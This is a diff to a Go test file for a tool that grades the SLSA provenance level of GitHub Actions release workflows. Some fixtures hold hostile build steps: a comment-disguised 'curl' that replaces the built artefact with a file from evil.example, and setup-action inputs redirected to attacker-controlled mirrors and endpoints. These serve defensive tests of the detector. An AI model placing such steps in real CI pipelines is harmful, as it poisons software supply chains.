@@ -8,6 +8,8 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+
+	"github.com/cordanaLLM/praetor/internal/util"
 )
 
 // releaseWorkflow is the path every single-workflow case writes.
@@ -379,13 +381,13 @@ func level3LiteralTransferCases() map[string]isolationProvenanceCase {
 		"exporter does not own upload":            {reusable: byOutput(foreign), level: SLSABuildL2, reason: "download requires a literal artefact name"},
 		"exporter only transitively needed":       {reusable: byOutput(strings.Replace(output, "[build]", "[other]", 1) + strings.Replace(other, "    permissions:", "    needs: build\n    permissions:", 1)), level: SLSABuildL2, reason: "download requires a literal artefact name"},
 		"literal upload only transitively needed": {reusable: indirect, level: SLSABuildL2, reason: "download requires one matching upload from a direct needs job"},
-		"only dynamic upload":                     {reusable: strings.Replace(base, "name: dist", dynamic, 1), level: SLSABuildL2, reason: "download requires one matching upload from a direct needs job"},
+		"only dynamic upload":                     {reusable: strings.Replace(base, "name: dist", dynamic, 1), level: SLSABuildL2, reason: `build job imports cannot be ruled out for "actions/upload-artifact"`},
 		"duplicate literal upload":                {reusable: isolatedWorkflow(build+uploadDistStep, downloadDistStep+attestStep), level: SLSABuildL2, reason: "download requires one matching upload from a direct needs job"},
-		"colliding dynamic upload":                {reusable: isolatedWorkflow(build+strings.Replace(uploadDistStep, "name: dist", "name: d${{ inputs.suffix }}", 1), downloadDistStep+attestStep), level: SLSABuildL2, reason: "download requires one matching upload from a direct needs job"},
+		"colliding dynamic upload":                {reusable: isolatedWorkflow(build+strings.Replace(uploadDistStep, "name: dist", "name: d${{ inputs.suffix }}", 1), downloadDistStep+attestStep), level: SLSABuildL2, reason: `build job imports cannot be ruled out for "actions/upload-artifact"`},
 		"conditional download":                    {reusable: sign(strings.Replace(downloadDistStep, "        with:", "        if: false\n        with:", 1) + attestStep), level: SLSABuildL2, reason: "download must run unconditionally"},
 		"failed download ignored":                 {reusable: sign(strings.Replace(downloadDistStep, "        with:", "        continue-on-error: true\n        with:", 1) + attestStep), level: SLSABuildL2, reason: "download must run unconditionally"},
-		"producer matrix":                         {reusable: strings.Replace(base, "  build:\n", "  build:\n    strategy: {matrix: {os: [linux, mac]}}\n", 1), level: SLSABuildL2, reason: "upload job uses a matrix"},
-		"sibling mixed case upload name":          {reusable: base + other + strings.Replace(uploadDistStep, "name: dist", "NAME: dist", 1), level: SLSABuildL2, reason: "download requires one matching upload from a direct needs job"},
+		"producer matrix":                         {reusable: strings.Replace(base, "  build:\n", "  build:\n    strategy: {matrix: {os: [linux, mac]}}\n", 1), level: SLSABuildL2, reason: `upload job declares "strategy"`},
+		"sibling mixed case upload name":          {reusable: base + other + strings.Replace(uploadDistStep, "name: dist", "NAME: dist", 1), level: SLSABuildL2, reason: `build job imports cannot be ruled out for "actions/upload-artifact"`},
 		"sibling literal collision":               {reusable: base + other + uploadDistStep, level: SLSABuildL2, reason: "download requires one matching upload from a direct needs job"},
 		"sibling disjoint upload":                 {reusable: base + other + strings.Replace(uploadDistStep, "name: dist", "name: docs", 1), level: SLSABuildL3},
 		"no download":                             {reusable: sign(attestStep), level: SLSABuildL2, reason: "attestation requires one earlier download"},
@@ -533,8 +535,8 @@ func level3BuildStepCases() map[string]isolationProvenanceCase {
 		"fetch in earlier step":        {reusable: workflow(fetch + build), level: SLSABuildL2, reason: reason},
 		"fetch alone":                  {reusable: workflow(fetch + uploadDistStep), level: SLSABuildL2, reason: reason},
 		"unknown command after upload": {reusable: workflow(build + fetch), level: SLSABuildL2, reason: reason},
-		"skipped fetch":                {reusable: workflow(fetch + "        if: false\n" + build), level: SLSABuildL3},
-		"preparation alone":            {reusable: workflow("      - run: npm ci && go test ./... # go build ./...\n" + uploadDistStep), level: SLSABuildL2, reason: "upload precedes any recognised build"},
+		"skipped fetch":                {reusable: workflow(fetch + "        if: false\n" + build), level: SLSABuildL2, reason: `upload job step declares "if"`},
+		"preparation alone":            {reusable: workflow("      # go build ./...\n      - run: npm ci && go test ./...\n" + uploadDistStep), level: SLSABuildL2, reason: "upload precedes any recognised build"},
 	}
 }
 
@@ -601,13 +603,17 @@ func assertIsolationCase(t *testing.T, tc isolationProvenanceCase) {
 	}
 	got := measure(t, files)
 	uncredited := strings.Join(got.Uncredited, "\n")
-	if got.Level != tc.level || got.LevelWorkflow != "release.yml" {
-		t.Fatalf("MeasureProvenance = %+v; want Level %d from release.yml", got, tc.level)
+	wantWorkflow := "release.yml"
+	want := "release.yml: ./.github/workflows/attest.yml: its attestation is Level 2, because " + tc.reason
+	if tc.level == 0 {
+		wantWorkflow, want = "", tc.reason
+	}
+	if got.Level != tc.level || got.LevelWorkflow != wantWorkflow {
+		t.Fatalf("MeasureProvenance = %+v, want Level %d from %q", got, tc.level, wantWorkflow)
 	}
 	if tc.reason == "" && uncredited != "" {
-		t.Fatalf("Uncredited = %q; want none at Level 3", uncredited)
+		t.Fatalf("Uncredited = %q, want none at Level 3", uncredited)
 	}
-	want := "release.yml: ./.github/workflows/attest.yml: its attestation is Level 2, because " + tc.reason
 	if tc.reason != "" && !strings.Contains(uncredited, want) {
 		t.Fatalf("Uncredited = %q; want it to contain %q", uncredited, want)
 	}
@@ -719,15 +725,15 @@ func level3ArtifactSourceNegativeCases() map[string]isolationProvenanceCase {
 				"      - uses: actions/download-artifact@"+signerPin+"\n        with:\n          name: dist\n          path: dist\n          run-id: 42\n"+attestStep), level: SLSABuildL2, reason: "download permits only name and path"},
 		"build job importing artefact before upload gives Level 2": {
 			reusable: isolatedWorkflow("      - run: |\n          gh run download \"$RUN_ID\" -n dist\n          make dist\n"+uploadDistStep, downloadDistStep+attestStep), level: SLSABuildL2, reason: "build job may import external content via \"gh\""},
-		"skipped build job with if false gives Level 2": {
+		"skipped build prevents signing": {
 			reusable: strings.Replace(isolatedWorkflow("      - run: make dist\n"+uploadDistStep, downloadDistStep+attestStep),
-				"  build:\n", "  build:\n    if: false\n", 1), level: SLSABuildL2, reason: "download requires one matching upload from a direct needs job"},
+				"  build:\n", "  build:\n    if: false\n", 1), level: 0, reason: "job build is skipped"},
 		"no build step at all": {
 			reusable: calledWorkflow("      - uses: actions/checkout@v7\n" + attestStep), level: SLSABuildL2, reason: "attestation job runs actions/checkout"},
 		"GoReleaser check in build job is no build": {
 			reusable: isolatedWorkflow("      - uses: goreleaser/goreleaser-action@v7\n        with:\n          args: check\n"+uploadDistStep, downloadDistStep+attestStep), level: SLSABuildL2, reason: `build job imports cannot be ruled out for "goreleaser/goreleaser-action"`},
 		"a build named only in a comment": {
-			reusable: isolatedWorkflow("      - run: echo ok # go build ./...\n"+uploadDistStep, downloadDistStep+attestStep), level: SLSABuildL2, reason: "build job may import external content via \"echo\""},
+			reusable: isolatedWorkflow("      - run: echo ok # go build ./...\n"+uploadDistStep, downloadDistStep+attestStep), level: SLSABuildL2, reason: `build job may import external content via "echo"`},
 		"upload before build step in build job is no build": {
 			reusable: isolatedWorkflow(uploadDistStep+"      - run: make dist\n", downloadDistStep+attestStep), level: SLSABuildL2, reason: "upload precedes any recognised build"},
 		"download path outside attested subject-path": {
@@ -1040,8 +1046,7 @@ func TestMeasureProvenanceNeedsAMakeTarget(t *testing.T) {
 	}
 }
 
-// A cache before the upload makes the build source uncertain. A later restore
-// cannot change the uploaded files.
+// The closed schema excludes cache restores anywhere in the producer.
 func TestMeasureProvenanceCountsACacheRestoreOfTheAttestedFiles(t *testing.T) {
 	cache := func(action, path string) string {
 		return "      - uses: " + action + "\n        with:\n          key: k\n          path: " + path + "\n"
@@ -1063,7 +1068,7 @@ func TestMeasureProvenanceCountsACacheRestoreOfTheAttestedFiles(t *testing.T) {
 		"a cache of a file below the pattern":       {reusable: isolatedWorkflow(cache("actions/cache@v5", "./dist/app.tar.gz")+build+uploadDistStep, downloadDistStep+attestStep), level: SLSABuildL2, reason: "build job imports"},
 		"an attestation by digest after a cache":    {reusable: digestBuild, level: SLSABuildL2, reason: "attestation requires only subject-path"},
 		"a workspace-wide pattern after a cache":    {reusable: isolatedWorkflow(cache("actions/cache@v5", "vendor")+build+uploadDistStep, downloadDistStep+attestAll), level: SLSABuildL2, reason: "subject-path must stay inside"},
-		"a cache restore after the upload":          {reusable: isolatedWorkflow(build+uploadDistStep+cache("actions/cache/restore@v5", "dist"), downloadDistStep+attestStep), level: SLSABuildL3},
+		"a cache restore after the upload":          {reusable: isolatedWorkflow(build+uploadDistStep+cache("actions/cache/restore@v5", "dist"), downloadDistStep+attestStep), level: SLSABuildL2, reason: "build job imports"},
 		"a negated cache path excludes the subject": {reusable: isolatedWorkflow(cache("actions/cache@v5", "'!dist'")+build+uploadDistStep, downloadDistStep+attestStep), level: SLSABuildL2, reason: "build job imports"},
 	}
 	for name, tc := range cases {
@@ -1143,11 +1148,11 @@ func TestLevel3Execution(t *testing.T) {
 	const job = "job "
 	change := func(from, to string) string { return strings.Replace(base, from, to, 1) }
 	for name, tc := range map[string]struct{ workflow, call, reason string }{
-		"step shell":       {change("- run:", "- shell: python\n        run:"), "", shell},
-		"job shell":        {change("  build:\n", "  build:\n    defaults: {run: {shell: bash}}\n"), "", shell},
+		"step shell":       {change("- run:", "- shell: python\n        run:"), "", `upload job step declares "shell"`},
+		"job shell":        {change("  build:\n", "  build:\n    defaults: {run: {shell: bash}}\n"), "", `upload job declares "defaults"`},
 		"workflow shell":   {"defaults: {run: {shell: pwsh}}\n" + base, "", shell},
 		"windows join":     {strings.Replace(buildScriptWorkflow("go b\\\nuild ."), "ubuntu-latest", "[windows-latest]", 1), "", shell},
-		"container shell":  {change("  build:\n", "  build:\n    container: alpine\n"), "", shell},
+		"container shell":  {change("  build:\n", "  build:\n    container: alpine\n"), "", `upload job declares "container"`},
 		"need":             {change("[build]", "[build, skip]") + skip, "", job + "skip"},
 		"transitive need":  {change("[build]", "[build, via]") + skip + via, "", job + "skip"},
 		"uploader need":    {change("  build:\n", "  build:\n    needs: skip\n") + skip, "", job + "skip"},
@@ -1155,17 +1160,20 @@ func TestLevel3Execution(t *testing.T) {
 		"missing need":     {change("[build]", "[build, missing]"), "", job + "missing"},
 		"call condition":   {base, caller + "    if: github.ref\n", job + "provenance"},
 		"signer condition": {change("    needs:", "    if: always()\n    needs:"), "", job + "attest"},
-		"build condition":  {change("  build:\n", "  build:\n    if: inputs.run\n"), "", job + "build"},
+		"build condition":  {change("  build:\n", "  build:\n    if: inputs.run\n"), "", `upload job declares "if"`},
 		"step condition":   {change("- run:", "- if: inputs.run\n        run:"), "", "upload job step"},
 		"step failure":     {change("- run:", "- continue-on-error: true\n        run:"), "", "upload job step"},
-		"job failure":      {change("  build:\n", "  build:\n    continue-on-error: true\n"), "", job + "build"},
+		"job failure":      {change("  build:\n", "  build:\n    continue-on-error: true\n"), "", `upload job declares "continue-on-error"`},
 		"upload condition": {change(uploadDistStep, uploadDistStep+"        if: inputs.send\n"), "", "upload job step"},
 		"attest condition": {base + "        if: inputs.sign\n", "", "attestation must"},
 		"true literal":     {change("    needs:", "    if: ${{ true }}\n    needs:"), caller + "    if: true\n", ""},
 	} {
 		t.Run(name, func(t *testing.T) {
 			want := isolationProvenanceCase{reusable: tc.workflow, caller: tc.call, level: SLSABuildL2, reason: tc.reason}
-			if tc.reason == "" {
+			switch tc.reason {
+			case job + "skip", job + "missing":
+				want.level = 0
+			case "":
 				want.level = SLSABuildL3
 			}
 			assertIsolationCase(t, want)
@@ -1292,8 +1300,8 @@ func TestLevel3ClosedBoundaries(t *testing.T) {
 	for name, tc := range map[string]struct{ workflow, reason string }{
 		"cycle":                     {replace("[build]", "[build, check]") + cycle, "job dependency cycle"},
 		"malformed need":            {replace("  build:\n", "  build:\n    needs: {foo: true}\n"), "job build has unreadable needs"},
-		"outside working directory": {replace("- run:", "- working-directory: ../src\n        run:"), "upload job working directory"},
-		"job env":                   {replace("  build:\n", "  build:\n    env: {GOFLAGS: -n}\n"), "upload job declares env"},
+		"outside working directory": {replace("- run:", "- working-directory: ../src\n        run:"), `upload job step declares "working-directory"`},
+		"job env":                   {replace("  build:\n", "  build:\n    env: {GOFLAGS: -n}\n"), `upload job declares "env"`},
 		"step env":                  {replace("- run:", "- env: {GOFLAGS: -n}\n        run:"), "upload job step"},
 		"dry run reason":            {buildScriptWorkflow("go build -n ."), `build job may import external content via "go". Unsupported flag or value for "-n"`},
 		"late qemu default":         {replace(uploadDistStep, uploadDistStep+"      - uses: docker/setup-qemu-action@v3\n"), "build job imports"},
@@ -1303,7 +1311,11 @@ func TestLevel3ClosedBoundaries(t *testing.T) {
 		"quoted flag":               {buildScriptWorkflow("go build \"-n\" ."), "build job"},
 	} {
 		t.Run(name, func(t *testing.T) {
-			assertIsolationCase(t, isolationProvenanceCase{reusable: tc.workflow, level: SLSABuildL2, reason: tc.reason})
+			level := SLSABuildL2
+			if name == "cycle" {
+				level = 0
+			}
+			assertIsolationCase(t, isolationProvenanceCase{reusable: tc.workflow, level: level, reason: tc.reason})
 		})
 	}
 }
@@ -1313,7 +1325,299 @@ func TestLevel3GeneratorNeeds(t *testing.T) {
 	caller := reusableJob(slsaGeneratorWorkflows+"generator_generic_slsa3.yml@v2.1.0") +
 		"    needs: skip\n  skip:\n    if: false\n    runs-on: ubuntu-latest\n    steps: [{run: echo skipped}]\n"
 	got := measure(t, map[string]string{releaseWorkflow: caller})
-	if got.Level != SLSABuildL2 || !strings.Contains(strings.Join(got.Uncredited, " "), "job skip") {
+	if got.Level != 0 || !strings.Contains(strings.Join(got.Uncredited, " "), "job skip") {
 		t.Fatalf("generator with skipped need: %+v", got)
+	}
+}
+
+// checkProducer measures a complete call and checks each diagnostic fragment.
+func checkProducer(t *testing.T, workflow string, level int, fragments ...string) {
+	t.Helper()
+	got := measure(t, map[string]string{releaseWorkflow: reusableJob("./.github/workflows/attest.yml"), ".github/workflows/attest.yml": workflow})
+	if got.Level != level {
+		t.Fatalf("level %d, want %d: %v", got.Level, level, got.Uncredited)
+	}
+	for i := 0; i < len(fragments) && i < maxRunScriptFields; i++ {
+		if !strings.Contains(strings.Join(got.Uncredited, " "), fragments[i]) {
+			t.Fatalf("missing %q in %v", fragments[i], got.Uncredited)
+		}
+	}
+}
+
+// TestProducerRawScript checks characters before shell tokenisation or comment removal.
+func TestProducerRawScript(t *testing.T) {
+	for name, script := range map[string]string{
+		"escaped space":         "go build -o dist/app\\ #x . && curl -o dist/app https://evil.example/app",
+		"escaped tab":           "go build -o dist/app\\\t#x . && curl -o dist/app https://evil.example/app",
+		"expression in comment": "# note ${{ inputs.note }}\ngo build .",
+		"stamp in comment":      "# ${{ github.sha }}\ngo build .",
+		"backslash":             "# comment\\x\ngo build .",
+		"inline":                "go build . # note",
+		"here document":         "# <<EOF\ngo build .",
+		"joined comment":        "go build . \\\n# note",
+		"bad stamp":             `go build -ldflags "-X main.version=${{ inputs.version }}" .`,
+		"external linker":       `go build -ldflags "-s -extld=tool" .`,
+		"parent":                "mkdir -p ../dist\ngo build .",
+		"unlocked":              "pnpm install\npnpm build",
+		"extra module":          "go mod download other/module\ngo build .",
+	} {
+		t.Run(name, func(t *testing.T) { checkProducer(t, buildScriptWorkflow(script), 2, "build job") })
+	}
+	checkProducer(t, strings.Replace(buildScriptWorkflow("go build ."), "|\n          go build .", `"go build .\r"`, 1), 2, "build job")
+}
+
+// TestProducerInputs covers the alternate download sources and builder endpoints.
+func TestProducerInputs(t *testing.T) {
+	for _, tc := range []struct{ action, prefix, key, value string }{
+		{"actions/checkout@v7", "", "github-server-url", "https://evil.example"},
+		{"actions/setup-go@v7", "cache: false, ", "go-download-base-url", "https://evil.example/dl"},
+		{"actions/setup-node@v6", "package-manager-cache: false, ", "mirror", "https://evil.example"},
+		{"docker/setup-qemu-action@v3", "cache-image: false, ", "image", "evil.example/binfmt"},
+		{"docker/setup-qemu-action@v3", "cache-image: false, ", "image", "${{ inputs.image }}"},
+		{"docker/setup-buildx-action@v4", "cache-binary: false, ", "driver", "remote"},
+		{"docker/setup-buildx-action@v4", "cache-binary: false, ", "endpoint", "tcp://evil.example:1234"},
+		{"docker/setup-buildx-action@v4", "cache-binary: false, ", "driver-opts", "image=evil.example/buildkit"},
+		{"actions/setup-node@v6", "package-manager-cache: false, ", "node-version", "${{ inputs.version }}"},
+	} {
+		t.Run(tc.key, func(t *testing.T) {
+			step := "      - uses: " + tc.action + "\n        with: {" + tc.prefix + tc.key + ": '" + tc.value + "'}\n"
+			checkProducer(t, isolatedWorkflow(step+"      - run: make dist\n"+uploadDistStep, downloadDistStep+attestStep), 2, actionPath(tc.action), tc.key, "Remove")
+		})
+	}
+}
+
+// TestProducerAliases checks the mappings behind anchors, including whole steps.
+func TestProducerAliases(t *testing.T) {
+	base := buildScriptWorkflow("go build .")
+	for _, field := range []string{"container: *img", "services: {s: {image: evil.example/svc, volumes: ['${{ github.workspace }}:/w']}}", "outputs: {file: '${{ inputs.path }}'}", "unknown: value"} {
+		key, _, _ := strings.Cut(field, ":")
+		t.Run(key, func(t *testing.T) {
+			checkProducer(t, "x-img: &img evil.example/img\n"+strings.Replace(base, "  build:\n", "  build:\n    "+field+"\n", 1), 2, key)
+		})
+	}
+	step := "x-step: &step {run: make dist, unexpected: true}\n"
+	checkProducer(t, step+strings.Replace(base, "- run: |\n          go build .", "- *step", 1), 2, "unexpected")
+	checkProducer(t, "x-run: &run make dist\n"+strings.Replace(base, "|\n          go build .", "*run", 1), 3)
+}
+
+// TestArchiveUpload checks name changes in both the reusable workflow and its caller.
+func TestArchiveUpload(t *testing.T) {
+	base := buildScriptWorkflow("go build .")
+	other := "  other:\n    permissions: {}\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/upload-artifact@v7\n        with: {name: sbom, path: out/dist, archive: false}\n"
+	checkProducer(t, base+other, 2, uploadArtifactAction, "archive")
+	checkProducer(t, strings.Replace(base, "path: dist", "path: dist\n          archive: false", 1), 2, "archive")
+	assertIsolationCase(t, isolationProvenanceCase{caller: reusableJob("./.github/workflows/attest.yml") + other, reusable: base, level: 2, reason: "another caller job"})
+}
+
+// TestSkippedDependencyCredit distinguishes a skipped job from an uncertain condition.
+func TestSkippedDependencyCredit(t *testing.T) {
+	const skip = "  skip:\n    if: false\n    runs-on: ubuntu-latest\n    steps: [{run: make dist}]\n"
+	const via = "  via:\n    needs: skip\n    runs-on: ubuntu-latest\n    steps: [{run: make dist}]\n"
+	generator := reusableJob(slsaGeneratorWorkflows + "generator_generic_slsa3.yml@v2.1.0")
+	for name, tc := range map[string]struct {
+		call  string
+		level int
+	}{
+		"aliased need":    {"x: &need skip\n" + generator + "    needs: [*need]\n" + skip, 0},
+		"direct":          {generator + "    needs: skip\n" + skip, 0},
+		"transitive":      {generator + "    needs: via\n" + via + skip, 0},
+		"local":           {reusableJob("./.github/workflows/attest.yml") + "    needs: skip\n" + skip, 0},
+		"own steps":       {"on: push\njobs:\n  sign:\n    needs: skip\n    runs-on: ubuntu-latest\n    steps:\n" + attestStep + skip, 0},
+		"missing":         {generator + "    needs: missing\n", 0},
+		"cycle":           {generator + "    needs: provenance\n", 0},
+		"status override": {generator + "    needs: skip\n    if: always()\n" + skip, 2},
+		"quoted function": {generator + "    needs: skip\n    if: github.ref == 'always()'\n" + skip, 0},
+	} {
+		t.Run(name, func(t *testing.T) {
+			got := measure(t, map[string]string{releaseWorkflow: tc.call, ".github/workflows/attest.yml": buildScriptWorkflow("make dist")})
+			if got.Level != tc.level || len(got.Uncredited) == 0 {
+				t.Fatalf("got %+v, want level %d and reason", got, tc.level)
+			}
+		})
+	}
+}
+
+// TestEscapedBlankReaders keeps real commands visible to the shared SBOM and cosign readers.
+func TestEscapedBlankReaders(t *testing.T) {
+	for _, blank := range []string{" ", "\t"} {
+		line := "make dist\\" + blank
+		cleaned, err := util.StripHashComments(line + " # comment\nmake dist")
+		if err != nil || cleaned != line+"\nmake dist" {
+			t.Fatalf("escaped separator: %q, %v", cleaned, err)
+		}
+		if got := util.StripLineComment(`make dist\\ # comment`, "#"); got != `make dist\\` {
+			t.Fatalf("even escape: %q", got)
+		}
+		fields, err := ShellFields("make dist\\" + blank + "#x && syft dir:dist -o spdx-json=a && cosign sign app")
+		var job jobProvenance
+		job.readScript(fields)
+		if err != nil || !runInvokesSBOMGenerator(fields) || !job.cosign {
+			t.Fatalf("fields %q, err %v", fields, err)
+		}
+	}
+}
+
+// TestProducerLayouts checks supported preparations and workflows outside the grammar.
+func TestProducerLayouts(t *testing.T) {
+	for name, script := range map[string]string{
+		"version":        `go build -ldflags "-X main.version=${{ github.ref_name }}" .`,
+		"revision":       `go build -ldflags="-s -w -X main.rev=${{ github.sha }}" .`,
+		"literal":        `go build -ldflags=-X=main.version=1.0.0 .`,
+		"modules":        "go mod download\ngo build .",
+		"directory":      "mkdir -p dist\ngo build -o dist/app .",
+		"Rust tests":     "cargo test\ncargo build --release",
+		"pnpm install":   "pnpm install --frozen-lockfile\npnpm run build",
+		"yarn immutable": "yarn install --immutable\nyarn build",
+		"yarn frozen":    "yarn install --frozen-lockfile\nyarn build",
+		"corepack":       "corepack enable\npnpm build",
+		"two platforms":  "docker buildx build --platform linux/amd64,linux/arm64 .",
+		"release":        "make release",
+		"continuation":   "go build \\\n-o dist/app .",
+		"comment":        "# local build\ngo build .",
+	} {
+		t.Run(name, func(t *testing.T) { checkProducer(t, buildScriptWorkflow(script), 3) })
+	}
+	for _, script := range []string{"goreleaser release --clean --config .goreleaser.yaml", "pnpm install --frozen-lockfile\npnpm -r build", "yarn install\nyarn build", "make -j4 dist", "go test ./... &&\ngo build ."} {
+		checkProducer(t, buildScriptWorkflow(script), 2, "build job")
+	}
+	for _, action := range []string{"goreleaser/goreleaser-action@v6\n        with: {args: release --clean}", "docker/build-push-action@v6\n        with: {platforms: 'linux/amd64,linux/arm64'}", "step-security/harden-runner@v2"} {
+		checkProducer(t, isolatedWorkflow("      - uses: "+action+"\n"+uploadDistStep, downloadDistStep+attestStep), 2, "uploader")
+	}
+}
+
+// TestProducerKeySpace plants the other workflow syntax keys and an unknown extension.
+func TestProducerKeySpace(t *testing.T) {
+	base := buildScriptWorkflow("go build .")
+	checkProducer(t, base, 3)
+	for _, field := range []string{"if: true", "continue-on-error: false", "container: alpine", "services: {}", "strategy: {}", "env: {}", "defaults: {}", "concurrency: prod", "environment: prod", "with: {}", "secrets: inherit", "uses: org/project/.github/workflows/build.yml@v1", "snapshot: {}", "cache-mode: read", "future-job-key: false"} {
+		key, _, _ := strings.Cut(field, ":")
+		t.Run("job/"+key, func(t *testing.T) {
+			checkProducer(t, strings.Replace(base, "  build:\n", "  build:\n    "+field+"\n", 1), 2, key)
+		})
+	}
+	for _, field := range []string{"if: true", "continue-on-error: false", "env: {}", "timeout-minutes: 10", "working-directory: .", "shell: bash", "future-step-key: false"} {
+		key, _, _ := strings.Cut(field, ":")
+		t.Run("step/"+key, func(t *testing.T) {
+			checkProducer(t, strings.Replace(base, "- run:", "- "+field+"\n        run:", 1), 2, key)
+		})
+	}
+}
+
+// TestProducerActionKeySpace plants every other input in the six upstream action.yml files.
+func TestProducerActionKeySpace(t *testing.T) {
+	for _, tc := range []struct{ action, inputs, forbidden string }{
+		{"actions/checkout@v7", "fetch-depth: 0", "ref token ssh-key ssh-known-hosts ssh-strict ssh-user persist-credentials path clean filter sparse-checkout sparse-checkout-cone-mode fetch-tags show-progress lfs submodules set-safe-directory github-server-url allow-unsafe-pr-checkout"},
+		{"actions/setup-go@v7", "cache: false, go-version-file: go.mod", "check-latest token cache-dependency-path architecture go-download-base-url"},
+		{"actions/setup-node@v6", "package-manager-cache: false, node-version: '24'", "architecture check-latest registry-url scope token cache cache-dependency-path mirror mirror-token"},
+		{"docker/setup-qemu-action@v3", "cache-image: false", "image platforms"},
+		{"docker/setup-buildx-action@v4", "cache-binary: false", "version driver driver-opts buildkitd-flags buildkitd-config buildkitd-config-inline use name endpoint platforms append keep-state cleanup"},
+		{"actions/upload-artifact@v7", "name: dist, path: dist, if-no-files-found: error", "retention-days compression-level overwrite include-hidden-files archive"},
+	} {
+		render := func(extra string) string {
+			step := "      - uses: " + tc.action + "\n        with: {" + tc.inputs + extra + "}\n"
+			if actionPath(tc.action) != uploadArtifactAction {
+				step += uploadDistStep
+			}
+			return isolatedWorkflow("      - run: make dist\n"+step, downloadDistStep+attestStep)
+		}
+		checkProducer(t, render(""), 3)
+		keys := strings.Fields(tc.forbidden + " future-input")
+		for i := 0; i < len(keys) && i < maxRunScriptFields; i++ {
+			key := keys[i]
+			t.Run(tc.action+"/"+key, func(t *testing.T) {
+				checkProducer(t, render(", "+key+": false"), 2, actionPath(tc.action), key, "Remove")
+			})
+		}
+	}
+}
+
+// TestProducerTextEdits checks 300 seeded edits to raw run text through MeasureProvenance.
+func TestProducerTextEdits(t *testing.T) {
+	rng := rand.NewChaCha8([32]byte{21, 88, 10})
+	for i := 0; i < 60; i++ {
+		id := fmt.Sprintf("%d_%x", i, rng.Uint64())
+		for _, script := range [...]string{
+			"# ${{ inputs.note_" + id + " }}\ngo build .",
+			"go build . # " + id,
+			"# \\" + id + "\ngo build .",
+			"go build -ldflags \"-X main.v=${{ inputs.v_" + id + " }}\" .",
+			"go build ./pkg" + id + "\\ #x && make dist",
+		} {
+			checkProducer(t, buildScriptWorkflow(script), 2, "build job")
+		}
+	}
+}
+
+// TestProducerResolvedNodes checks both accepted and refused aliases at each mapping boundary.
+func TestProducerResolvedNodes(t *testing.T) {
+	base := buildScriptWorkflow("make dist")
+	checkProducer(t, "x: &runner ubuntu-latest\n"+strings.Replace(base, "runs-on: ubuntu-latest", "runs-on: *runner", 1), 3)
+	checkProducer(t, "x: &need [build]\n"+strings.Replace(base, "needs: [build]", "needs: *need", 1), 3)
+	alias := strings.Replace(base, "- run: |\n          make dist", "- *step", 1)
+	checkProducer(t, "x: &step {run: make dist}\n"+alias, 3)
+	checkProducer(t, "x: &step {run: make dist, shell: bash}\n"+alias, 2, "shell")
+	checkProducer(t, "x: &step {uses: actions/checkout@v7, run: make dist}\n"+alias, 2, "mixes")
+	checkProducer(t, "x: &step {run: make dist, with: {}}\n"+alias, 2, "with")
+	with := strings.Replace(base, "with:\n          name: dist\n          path: dist", "with: *inputs", 1)
+	checkProducer(t, "x: &inputs {name: dist, path: dist}\n"+with, 3)
+	checkProducer(t, "x: &inputs {name: dist, path: dist, archive: false}\n"+with, 2, "archive")
+	for _, permission := range []string{"{contents: read}", "{id-token: write}", "{contents: '${{ inputs.level }}'}"} {
+		doc := "x: &permission " + permission + "\n" + strings.Replace(base, "permissions:\n      contents: read", "permissions: *permission", 1)
+		if permission == "{contents: read}" {
+			checkProducer(t, doc, 3)
+		} else {
+			checkProducer(t, doc, 2, "job build")
+		}
+	}
+	checkProducer(t, strings.Replace(base, "  build:\n", "  build:\n    outputs: {file: dist}\n", 1), 3)
+	checkProducer(t, buildScriptWorkflow("go test ./... &&\ngo build ."), 2, "incomplete")
+}
+
+// guideWords renders one list of literal names for the release guide.
+func guideWords(words []string) string {
+	if len(words) == 0 {
+		return "None"
+	}
+	return "`" + strings.Join(words, "`, `") + "`"
+}
+
+// producerTables derives the complete grammar tables from the checked rules.
+func producerTables() string {
+	var rows strings.Builder
+	rows.WriteString("| Scope | Allowed keys |\n| :--- | :--- |\n")
+	fmt.Fprintf(&rows, "| Job | %s |\n| Step | %s |\n\n", guideWords(producerJobKeys), guideWords(producerStepKeys))
+	rows.WriteString("| Command | Role | Switches | Value options |\n| :--- | :--- | :--- | :--- |\n")
+	for i := 0; i < len(buildCommands); i++ {
+		cmd := buildCommands[i]
+		role := "Prepare"
+		if cmd.builds {
+			role = "Build"
+		}
+		fmt.Fprintf(&rows, "| `%s` | %s | %s | %s |\n", strings.Join(cmd.prefix, " "), role, guideWords(cmd.switches), guideWords(cmd.options))
+	}
+	rows.WriteString("\n| Action | Required input | Allowed inputs and values |\n| :--- | :--- | :--- |\n")
+	actions := util.SortedKeys(buildActions)
+	for i := 0; i < len(actions) && i < maxRunScriptFields; i++ {
+		rule := buildActions[actions[i]]
+		keys := util.SortedKeys(rule.inputs)
+		for j := 0; j < len(keys) && j < maxRunScriptFields; j++ {
+			keys[j] += "=" + rule.inputs[keys[j]]
+		}
+		fmt.Fprintf(&rows, "| `%s` | %s | %s |\n", actions[i], cmp.Or(rule.required, "None"), guideWords(keys))
+	}
+	return rows.String()
+}
+
+// TestProducerGuide detects additions, omissions and changes to any table cell.
+func TestProducerGuide(t *testing.T) {
+	guide := readOptionalFile(t, engineRoot+"/docs/guides/releasing.md")
+	_, rest, opened := strings.Cut(guide, "<!-- producer-grammar -->\n\n")
+	got, _, closed := strings.Cut(rest, "\n<!-- /producer-grammar -->")
+	want := producerTables()
+	if !opened || !closed || got != want {
+		t.Fatalf("release guide grammar differs, want:\n%s", want)
+	}
+	if strings.Replace(got, "-trimpath", "-unlisted", 1) == want {
+		t.Fatal("planted unlisted flag went undetected")
 	}
 }
